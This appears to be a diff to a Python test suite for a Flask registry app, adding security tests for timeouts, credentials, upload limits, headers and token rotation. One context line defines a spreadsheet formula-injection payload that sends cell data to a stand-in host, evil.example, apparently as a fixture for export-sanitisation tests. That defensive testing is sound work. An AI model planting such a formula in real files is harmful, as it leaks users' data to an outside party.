@@ -10,14 +10,16 @@ from openpyxl import load_workbook
 
 from cache_registry.api.commands import stdout_redirect
 from cache_registry.app import create_app
+from cache_registry.sync.auth import MissingCredentials, get_auth
 from cache_registry.sync.utils import _get_model
 from instance.settings import FGAS
 
 from testsuite import factories
 from testsuite.conftest import TEST_CONFIG
 
-# The package re-exports the `stocks` click command, which shadows the module.
+# Package-level names shadow these modules (`stocks` command, `utils`).
 stocks = importlib.import_module("cache_registry.sync.commands.stocks")
+sync_utils = importlib.import_module("cache_registry.sync.utils")
 
 FORMULA = '=HYPERLINK("http://evil.example/?"&A1,"click")'
 
@@ -194,3 +196,48 @@ def test_entrypoint_never_starts_debug_server():
     with open("docker-entrypoint.sh") as f:
         entrypoint = f.read()
     assert "flask run" not in entrypoint
+
+
+def test_upstream_requests_have_timeouts(app):
+    response = mock.Mock(status_code=200, headers={})
+    response.json.return_value = []
+    with mock.patch.object(sync_utils.requests, "get", return_value=response) as get:
+        sync_utils.get_response("https://api.example/x", {})
+    connect, read = get.call_args.kwargs["timeout"]
+    assert connect and read == 300
+
+
+@pytest.mark.parametrize("missing", ["API_USER", "API_PASSWORD"])
+def test_get_auth_requires_credentials(app, missing):
+    app.config[missing] = ""
+    with pytest.raises(MissingCredentials):
+        get_auth("API_USER", "API_PASSWORD")
+
+
+def test_upload_size_limit(client, app):
+    app.config["MAX_CONTENT_LENGTH"] = 1024
+    resp = client.post(
+        url_for("api.patches-import"),
+        upload_files=[("file", "patches.json", b"{}" + b" " * 2048)],
+        expect_errors=True,
+    )
+    assert resp.status_code == 413
+
+
+def test_security_headers(client):
+    resp = client.get(url_for("healthz"))
+    assert resp.headers["Cache-Control"] == "no-store"
+    assert resp.headers["X-Content-Type-Options"] == "nosniff"
+
+
+def test_multiple_api_tokens_for_rotation(app, anonymous_client):
+    app.config["API_TOKEN"] = "old-token, new-token"
+    url = url_for("healthz")
+    for token in ("old-token", "new-token"):
+        resp = anonymous_client.get(url, headers={"Authorization": token})
+        assert resp.status_code == 200
+    for token in ("", "old-token, new-token", "other"):
+        resp = anonymous_client.get(
+            url, headers={"Authorization": token}, expect_errors=True
+        )
+        assert resp.status_code == 401
